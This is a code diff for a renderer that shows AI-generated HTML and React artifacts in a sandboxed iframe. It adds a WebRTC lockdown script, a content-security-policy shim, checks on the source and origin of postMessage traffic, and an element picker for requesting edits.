+          '  function nativeMethod(proto, name) {',
+          '    var descriptor = proto ? getOwnPropertyDescriptor(proto, name) : null;',
+          '    return descriptor && typeof descriptor.value === "function" ? descriptor.value : null;',
+          '  }',
+          '  var addListener = nativeMethod(interfacePrototype(root, "EventTarget"), "addEventListener");',
+          '  var Observer = root.MutationObserver;',
+          '  var observe = nativeMethod(interfacePrototype(root, "MutationObserver"), "observe");',
+          '  var nodeTypeOf = nativeGetter(interfacePrototype(root, "Node"), "nodeType");',
+          '  var ownerDocumentOf = nativeGetter(interfacePrototype(root, "Node"), "ownerDocument");',
+          '  var defaultViewOf = nativeGetter(interfacePrototype(root, "Document"), "defaultView");',
+          '  var startContainerOf = nativeGetter(interfacePrototype(root, "Range"), "startContainer");',
+          '  function read(getter, target) {',
+          '    try {',
+          '      return getter ? apply(getter, target, []) : null;',
+          '    } catch (error) {',
+          '      return null;',
+          '    }',
+          '  }',
+          '  function viewOfDocument(doc) {',
+          '    return doc ? read(defaultViewOf, doc) : null;',
+          '  }',
+          '  function viewOfNode(node) {',
+          '    var container = read(startContainerOf, node) || node;',
+          '    var doc = read(nodeTypeOf, container) === 9 ? container : read(ownerDocumentOf, container);',
+          '    return viewOfDocument(doc);',
+          '  }',
+          '  function sweep(win) {',
+          '    var count = 0;',
+          '    try {',
+          '      count = win ? win.length : 0;',
+          '    } catch (error) {',
+          '      return;',
+          '    }',
+          '    for (var index = 0; index < count; index += 1) {',
+          '      try {',
+          '        guard(win[index]);',
+          '      } catch (error) {',
+          '        continue;',
+          '      }',
+          '    }',
+          '  }',
+          '  function isRtcName(name) {',
+          '    if (typeof name !== "string") return false;',
+          '    for (var prefix = 0; prefix < RTC_PREFIXES.length; prefix += 1) {',
+          '      var expected = RTC_PREFIXES[prefix];',
+          '      var matches = name.length >= expected.length;',
+          '      for (var at = 0; matches && at < expected.length; at += 1) {',
+          '        if (name[at] !== expected[at]) matches = false;',
+          '      }',
+          '      if (matches) return true;',
+          '    }',
+          '    return false;',
+          '  }',
+          '  function lockName(win, name) {',
+          '    try {',
+          '      delete win[name];',
+          '      defineProperty(win, name, {',
+          '        __proto__: null,',
+          '        value: undefined,',
+          '        writable: false,',
+          '        enumerable: false,',
+          '        configurable: false',
+          '      });',
+          '    } catch (error) {',
+          '      return;',
+          '    }',
+          '  }',
+          '  function lockGlobals(win) {',
+          '    for (var fixed = 0; fixed < LOCKED.length; fixed += 1) lockName(win, LOCKED[fixed]);',
+          '    var own;',
+          '    try {',
+          '      own = getOwnPropertyNames(win);',
+          '    } catch (error) {',
+          '      return;',
+          '    }',
+          '    for (var index = 0; index < own.length; index += 1) {',
+          '      if (isRtcName(own[index])) lockName(win, own[index]);',
+          '    }',
+          '  }',
+          '  function wrapGetter(proto, name, returnsDocument) {',
+          '    var descriptor = proto ? getOwnPropertyDescriptor(proto, name) : null;',
+          '    if (!descriptor || typeof descriptor.get !== "function" || !descriptor.configurable) return;',
+          '    var original = descriptor.get;',
+          '    defineProperty(proto, name, {',
+          '      __proto__: null,',
+          '      configurable: true,',
+          '      enumerable: descriptor.enumerable,',
+          '      get: function () {',
+          '        var value = apply(original, this, []);',
+          '        if (value) guard(returnsDocument ? viewOfDocument(value) : value);',
+          '        return value;',
+          '      }',
+          '    });',
+          '  }',
+          '  function wrapMethod(proto, name, after) {',
+          '    var descriptor = proto ? getOwnPropertyDescriptor(proto, name) : null;',
+          '    if (!descriptor || typeof descriptor.value !== "function" || !descriptor.configurable) return;',
+          '    var original = descriptor.value;',
+          '    defineProperty(proto, name, {',
+          '      __proto__: null,',
+          '      configurable: true,',
+          '      enumerable: descriptor.enumerable,',
+          '      writable: true,',
+          '      value: function () {',
+          '        var result;',
+          '        try {',
+          '          result = apply(original, this, arguments);',
+          '        } finally {',
+          '          after(this, result);',
+          '        }',
+          '        return result;',
+          '      }',
+          '    });',
+          '  }',
+          '  function wrapSetter(proto, name) {',
+          '    var descriptor = proto ? getOwnPropertyDescriptor(proto, name) : null;',
+          '    if (!descriptor || typeof descriptor.set !== "function" || !descriptor.configurable) return;',
+          '    var original = descriptor.set;',
+          '    defineProperty(proto, name, {',
+          '      __proto__: null,',
+          '      configurable: true,',
+          '      enumerable: descriptor.enumerable,',
+          '      get: descriptor.get,',
+          '      set: function (value) {',
+          '        try {',
+          '          apply(original, this, [value]);',
+          '        } finally {',
+          '          sweep(viewOfNode(this));',
+          '        }',
+          '      }',
+          '    });',
+          '  }',
+          '  function sweepAfter(target) {',
+          '    sweep(viewOfNode(target));',
+          '  }',
+          '  function guardReturnedDocument(target, doc) {',
+          '    guard(viewOfDocument(doc));',
+          '  }',
+          '  function guard(win) {',
+          '    if (!win) return;',
+          '    try {',
+          '      if (win[MARK] === true) return;',
+          '      defineProperty(win, MARK, { __proto__: null, value: true });',
+          '    } catch (error) {',
+          '      return;',
+          '    }',
+          '    lockGlobals(win);',
+          '    for (var frame = 0; frame < FRAME_ELEMENTS.length; frame += 1) {',
+          '      var frameProto = interfacePrototype(win, FRAME_ELEMENTS[frame]);',
+          '      try {',
+          '        wrapGetter(frameProto, "contentWindow", false);',
+          '        wrapGetter(frameProto, "contentDocument", true);',
+          '        wrapMethod(frameProto, "getSVGDocument", guardReturnedDocument);',
+          '      } catch (error) {',
+          '        continue;',
+          '      }',
+          '    }',
+          '    for (var owner = 0; owner < INSERTING_METHODS.length; owner += 1) {',
+          '      var methodProto = interfacePrototype(win, INSERTING_METHODS[owner][0]);',
+          '      for (var method = 1; method < INSERTING_METHODS[owner].length; method += 1) {',
+          '        try {',
+          '          wrapMethod(methodProto, INSERTING_METHODS[owner][method], sweepAfter);',
+          '        } catch (error) {',
+          '          continue;',
+          '        }',
+          '      }',
+          '    }',
+          '    for (var setterOwner = 0; setterOwner < INSERTING_SETTERS.length; setterOwner += 1) {',
+          '      var setterProto = interfacePrototype(win, INSERTING_SETTERS[setterOwner][0]);',
+          '      for (var setter = 1; setter < INSERTING_SETTERS[setterOwner].length; setter += 1) {',
+          '        try {',
+          '          wrapSetter(setterProto, INSERTING_SETTERS[setterOwner][setter]);',
+          '        } catch (error) {',
+          '          continue;',
+          '        }',
+          '      }',
+          '    }',
+          '    try {',
+          '      if (addListener)',
+          '        apply(addListener, win, [',
+          '          "load",',
+          '          function () {',
+          '            sweep(win);',
+          '          },',
+          '          true',
+          '        ]);',
+          '    } catch (error) {',
+          '      sweep(win);',
+          '    }',
+          '    try {',
+          '      if (Observer && observe)',
+          '        apply(',
+          '          observe,',
+          '          new Observer(function () {',
+          '            sweep(win);',
+          '          }),',
+          '          [win.document, { __proto__: null, childList: true, subtree: true }]',
+          '        );',
+          '    } catch (error) {',
+          '      sweep(win);',
+          '    }',
+          '    sweep(win);',
+          '  }',
+          '  guard(root);',
+          '})();',
+        ].join('\n');
+
+        // What every artifact document starts with, ahead of any of the
+        // artifact's own markup: its extra policy, DNS prefetch turned off,
+        // the WebRTC guard, then the runtime, the error reporter and the picker.
+        const AGI_RUNTIME_SHIM =
+          '<meta http-equiv="Content-Security-Policy" content="' +
+          ARTIFACT_FRAME_CSP_CONTENT +
+          '"><meta http-equiv="x-dns-prefetch-control" content="off"><script>' +
+          ARTIFACT_WEBRTC_GUARD_SOURCE +
+          '<' +
+          '/script><script>(' +
+          installAgiRuntime.toString() +
+          ')(window);(' +
+          installRuntimeErrorReporter.toString() +
+          ')(window);(' +
+          installFramePicker.toString() +
+          ')(window, ' +
+          installElementPicker.toString() +
+          ');<' +
+          '/script>';
+
+        // The shim goes first, so nothing the page writes runs before it or
+        // can keep it from running. A leading doctype stays in front of it, or
+        // the page would render in quirks mode; the HTML parser ends a doctype
+        // at its first `>` and skips only these whitespace characters before
+        // it. Searching for a `<head>` tag instead would also match one written
+        // inside a comment, and the shim would never run.
+        const LEADING_DOCTYPE = /^[\t\n\f\r ]*<!doctype[^>]*>/i;
+
+        function withRuntimeShim(html) {
+          const doctype = LEADING_DOCTYPE.exec(html);
+          if (!doctype) return AGI_RUNTIME_SHIM + html;
+          return doctype[0] + AGI_RUNTIME_SHIM + html.slice(doctype[0].length);
+        }
+
+        function inlineScriptJson(value) {
+          return JSON.stringify(value).replace(/</g, '\\u003c');
+        }
+
+        // A React artifact gets a document of its own in the same kind of frame
+        // as an HTML one: the pinned runtimes, Babel and the artifact's code
+        // all run there, never in this renderer.
+        function buildReactFrameDocument(source, runtimeScripts) {
+          const runtime = runtimeScripts
+            .map(function (cfg) {
+              return (
+                '<script src="' +
+                cfg.src +
+                '" integrity="' +
+                cfg.integrity +
+                '" crossorigin="anonymous" referrerpolicy="no-referrer"><' +
+                '/script>'
+              );
+            })
+            .join('');
+          return (
+            '<!doctype html><html><head><style>' +
+            ':root{color-scheme:light dark;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,"Helvetica Neue",Arial,sans-serif}' +
+            'html,body{margin:0;padding:0;height:100%;background:#fff;color:#111}' +
+            '</style></head><body><div id="react-root">Loading React…</div>' +
+            runtime +
+            '<script>(' +
+            mountReactInFrame.toString() +
+            ')(window, ' +
+            inlineScriptJson(source) +
+            ', ' +
+            inlineScriptJson(REACT_SOURCE_TRANSFORM) +
+            ');<' +
+            '/script></body></html>'
+          );
+        }
+
+        function rejectPendingRuntime(message) {
+          pendingRuntime.forEach(function (pending) {
+            replyToFrame(pending, { type: 'agi-runtime-response', ok: false, error: message });
+          });
+          pendingRuntime.clear();
+        }
+
+        function replyToFrame(pending, message) {
+          message.id = pending.frameId;
+          try {
+            pending.source.postMessage(message, '*');
+          } catch (error) {
+            return;
+          }
+        }
+
+        // A runtime request from the artifact frame, already checked to come
+        // from that frame's own window. Only this renderer talks to the parent,
+        // under its own ids, and the answer goes back to the asking window.
+        function acceptRuntimeRequest(source, data) {
+          if (
+            typeof data.id !== 'string' ||
+            data.id.length === 0 ||
+            data.id.length > MAX_FRAME_REQUEST_ID_CHARS
+          ) {
+            return;
+          }
+          const asker = { source: source, frameId: data.id };
+          function refuse(message) {
+            replyToFrame(asker, { type: 'agi-runtime-response', ok: false, error: message });
+          }
+          if (!runtimeEnabled || !parentOrigin) {
+            refuse(RUNTIME_UNAVAILABLE_MESSAGE);
+            return;
+          }
+          const request = data.request;
+          if (!request || typeof request !== 'object' || Array.isArray(request)) {
+            refuse('The request was not understood.');
+            return;
+          }
+          if (pendingRuntime.size >= MAX_PENDING_RUNTIME_REQUESTS) {
+            refuse('Too many requests are waiting. Wait for one to finish first.');
+            return;
+          }
+          runtimeSequence += 1;
+          const id = 'runtime-' + runtimeSequence;
+          pendingRuntime.set(id, asker);
+          postToParent({ type: 'runtime-request', id: id, request: request });
+        }
+
+        function answerRuntimeRequest(data) {
+          const pending = pendingRuntime.get(data.id);
+          if (!pending) return;
+          pendingRuntime.delete(data.id);
+          if (data.ok === true) {
+            replyToFrame(pending, {
+              type: 'agi-runtime-response',
+              ok: true,
+              value: data.value === undefined ? null : data.value,
+            });
+          } else {
+            replyToFrame(pending, {
+              type: 'agi-runtime-response',
+              ok: false,
+              error: String(data.error || 'The request failed. Try again.'),
+            });
+          }
+        }
+
+        function showError(msg) {
+          rootEl.hidden = false;
+          rootEl.innerHTML = '';
+          const pre = document.createElement('pre');
+          pre.id = 'error';
+          pre.textContent = msg;
+          rootEl.appendChild(pre);
+        }
+
+        function clipText(value, limit) {
+          const text = String(value || '');
+          return text.length > limit ? text.slice(0, limit - 1) + '…' : text;
+        }
+
+        // --------------------------------------------------------------
+        // Element picker for "Request edits". Inert until the parent sends
+        // { type: 'picker', active: true }, and switched off by the same
+        // message with active: false or by a new render. An artifact frame
+        // runs its own copy, switched by message once the frame has loaded;
+        // its selections are checked again here and moved into this
+        // document's viewport. The kinds this renderer draws itself (SVG,
+        // Mermaid, text and inert HTML) use the copy below.
+        // --------------------------------------------------------------
+        const PICKER_SELECTOR_LIMIT = 300;
+        const PICKER_TEXT_LIMIT = 200;
+        const PICKER_HTML_LIMIT = 600;
+        const PICKER_RECT_KEYS = ['x', 'y', 'width', 'height'];
+        const rendererPicker = installElementPicker(
+          window,
+          function () {
+            return rootEl;
+          },
+          function (message) {
+            postToParent(message);
+          },
+        );
+        let pickerWanted = false;
+        let artifactFrameKind = null;
+        let artifactFrameReady = false;
+        let artifactRenderErrorReported = false;
+
+        function postToFrame(message) {
+          const target = artifactFrame ? artifactFrame.contentWindow : null;
+          if (target) target.postMessage(message, '*');
+        }
+
+        function syncPicker() {
+          if (artifactFrame) {
+            rendererPicker.stop();
+            if (artifactFrameReady) postToFrame({ type: 'agi-picker', active: pickerWanted });
+            return;
+          }
+          if (pickerWanted) rendererPicker.start();
+          else rendererPicker.stop();
+        }
+
+        function forwardFrameSelection(selection) {
+          if (!pickerWanted || !artifactFrame || !selection || typeof selection !== 'object') {
+            return;
+          }
+          const rect = selection.rect;
+          if (
+            typeof selection.selector !== 'string' ||
+            typeof selection.text !== 'string' ||
+            typeof selection.html !== 'string' ||
+            !rect ||
+            typeof rect !== 'object'
+          ) {
+            return;
+          }
+          for (let index = 0; index < PICKER_RECT_KEYS.length; index += 1) {
+            const value = rect[PICKER_RECT_KEYS[index]];
+            if (typeof value !== 'number' || !Number.isFinite(value)) return;
+          }
+          const offset = artifactFrame.getBoundingClientRect();
+          postToParent({
+            type: 'picker-selection',
+            selection: {
+              selector: clipText(selection.selector, PICKER_SELECTOR_LIMIT),
+              text: clipText(selection.text, PICKER_TEXT_LIMIT),
+              html: clipText(selection.html, PICKER_HTML_LIMIT),
+              rect: {
+                x: Math.round(rect.x + offset.left),
+                y: Math.round(rect.y + offset.top),
+                width: Math.round(rect.width),
+                height: Math.round(rect.height),
+              },
+            },
+          });
+        }
+
+        // Escape with focus outside the artifact frame still cancels.
+        document.addEventListener(
+          'keydown',
+          function (event) {
+            if (event.key !== 'Escape' || !pickerWanted || !artifactFrame) return;
+            event.preventDefault();
+            postToParent({ type: 'picker-cancel' });
+          },
+          true,
+        );
+
+        // A message from the artifact frame's own window; anything the page
+        // sends is untrusted and checked here.
+        function acceptArtifactMessage(source, data) {
+          if (!data || typeof data !== 'object') return;
+          if (data.type === 'agi-artifact-runtime-error') {
+            relayRuntimeError(data);
+          } else if (data.type === 'agi-runtime-request') {
+            acceptRuntimeRequest(source, data);
+          } else if (data.type === 'picker-selection') {
+            forwardFrameSelection(data.selection);
+          } else if (data.type === 'picker-cancel') {
+            if (pickerWanted) postToParent({ type: 'picker-cancel' });
+          } else if (data.type === 'agi-artifact-render-error') {
+            if (artifactFrameKind !== 'react' || artifactRenderErrorReported) return;
+            if (typeof data.message !== 'string') return;
+            artifactRenderErrorReported = true;
+            const message = clipText(
+              data.message.replace(/\s+/g, ' ').trim(),
+              MAX_RENDER_ERROR_CHARS,
+            );
+            reportRenderError(message || 'The React artifact could not be rendered.');
+          }
+        }
+
+        function showRoot() {
+          idleEl.hidden = true;
+          rootEl.hidden = false;
+        }
+
+        // --------------------------------------------------------------
+        // Renderers, each takes the payload and writes into rootEl.
+        // --------------------------------------------------------------
+
+        /**
+         * HTML and React artifacts run here: a srcdoc frame sandboxed without
+         * allow-same-origin, so the page gets an opaque origin of its own and
+         * cannot reach this renderer, its storage or another artifact. A srcdoc
+         * frame is a real document load, so `<!doctype>`, `<head>`,
+         * `DOMContentLoaded` and the viewport all behave as they do when the
+         * file is opened from disk. The frame inherits this document's CSP.
+         * Artifact markup never goes into this document instead: a frame that
+         * cannot load leaves the panel empty rather than run the artifact on
+         * the shared origin.
+         */
+        function mountArtifactFrame(documentHtml, kind) {
+          rootEl.innerHTML = '';
+          const frame = document.createElement('iframe');
+          frame.className = 'artifact-frame';
+          frame.setAttribute('title', 'Artifact preview');
+          frame.setAttribute('sandbox', ARTIFACT_FRAME_SANDBOX);
+          frame.setAttribute('allow', 'fullscreen');
+          frame.setAttribute('referrerpolicy', 'no-referrer');
+          let loads = 0;
+          frame.addEventListener('load', function () {
+            if (artifactFrame !== frame) return;
+            loads += 1;
+            // A later load is the page navigating its own frame: the window
+            // that asked for AI or storage is gone.
+            if (loads > 1) rejectPendingRuntime('The app reloaded before this request finished.');
+            artifactFrameReady = true;
+            if (pickerWanted) postToFrame({ type: 'agi-picker', active: true });
+          });
+          frame.srcdoc = withRuntimeShim(documentHtml);
+          artifactFrame = frame;
+          artifactFrameKind = kind;
+          artifactFrameReady = false;
+          rootEl.appendChild(frame);
+        }
+
+        function renderHtml(payload) {
+          if (payload.runScripts === false) {
+            renderInertHtml(payload);
+            return;
+          }
+          mountArtifactFrame(String(payload.html || ''), 'html');
+        }
+
+        /**
+         * `runScripts: false` asks for markup only. It is drawn in this
+         * document, so it is sanitized first: no script, event handler or
+         * script URL survives, and nothing is drawn if the sanitizer did not
+         * load.
+         */
+        function renderInertHtml(payload) {
+          const purifier = window.DOMPurify;
+          if (!purifier) {
+            showError('HTML sanitizer unavailable');
+            return;
+          }
+          const clean = purifier.sanitize(String(payload.html || ''), {
+            USE_PROFILES: { html: true },
+            RETURN_DOM_FRAGMENT: true,
+          });
+          rootEl.innerHTML = '';
+          rootEl.appendChild(clean);
+        }
+
+        function renderReact(payload) {
+          const source = String(payload.code || payload.html || '');
+          mountArtifactFrame(buildReactFrameDocument(source, REACT_RUNTIME_SCRIPTS), 'react');
         }
 
         function renderSvg(payload) {
@@ -981,9 +1524,12 @@
           const kind = String(payload.kind || '').toLowerCase();
           rejectPendingRuntime('The app reloaded before this request finished.');
           resetRuntimeErrors();
+          artifactFrameKind = null;
+          artifactFrameReady = false;
+          artifactRenderErrorReported = false;
           runtimeEnabled = payload.runtime === true;
           pickerWanted = false;
-          stopPicker();
+          rendererPicker.stop();
           showRoot();
           try {
             switch (kind) {
@@ -1099,7 +1645,6 @@
           showError('Render error: ' + message);
           postToParent({ type: 'render-error', error: message });
         }
-        window.reportRenderError = reportRenderError;
 
         window.addEventListener('error', function (event) {
           if (event.target && event.target !== window) return;
@@ -1107,7 +1652,6 @@
         });
         window.addEventListener('unhandledrejection', function (event) {
           const reason = event.reason;
-          if (reason && reason.name === 'AgiRuntimeError') return;
           reportRenderError(reason && reason.message ? reason.message : String(reason));
         });
 
@@ -1118,10 +1662,11 @@
         }
 
         window.addEventListener('message', function (event) {
-          // The artifact's own frame reports only its errors, and only this
-          // render's frame on this renderer's origin is heard.
-          if (artifactFrame && event.source === artifactFrame.contentWindow) {
-            if (event.origin === window.location.origin) relayRuntimeError(event.data);
+          // The artifact frame is heard only from its own window, and only
+          // with the opaque origin its sandbox gives it.
+          const frameWindow = artifactFrame ? artifactFrame.contentWindow : null;
+          if (frameWindow && event.source === frameWindow) {
+            if (event.origin === 'null') acceptArtifactMessage(event.source, event.data);
             return;
           }
           // Origin alone is not enough: any window that can reach this frame
@@ -1140,19 +1685,9 @@
             dispatchRender(data);
           } else if (data.type === 'picker') {
             pickerWanted = data.active === true;
-            if (pickerWanted) startPicker();
-            else stopPicker();
+            syncPicker();
           } else if (data.type === 'runtime-response' && typeof data.id === 'string') {
-            const pending = pendingRuntime.get(data.id);
-            if (!pending) return;
-            pendingRuntime.delete(data.id);
-            if (data.ok === true) {
-              pending.resolve(data.value === undefined ? null : data.value);
-            } else {
-              pending.reject(
-                runtimeFailure(String(data.error || 'The request failed. Try again.')),
-              );
-            }
+            answerRuntimeRequest(data);
           }
         });
 
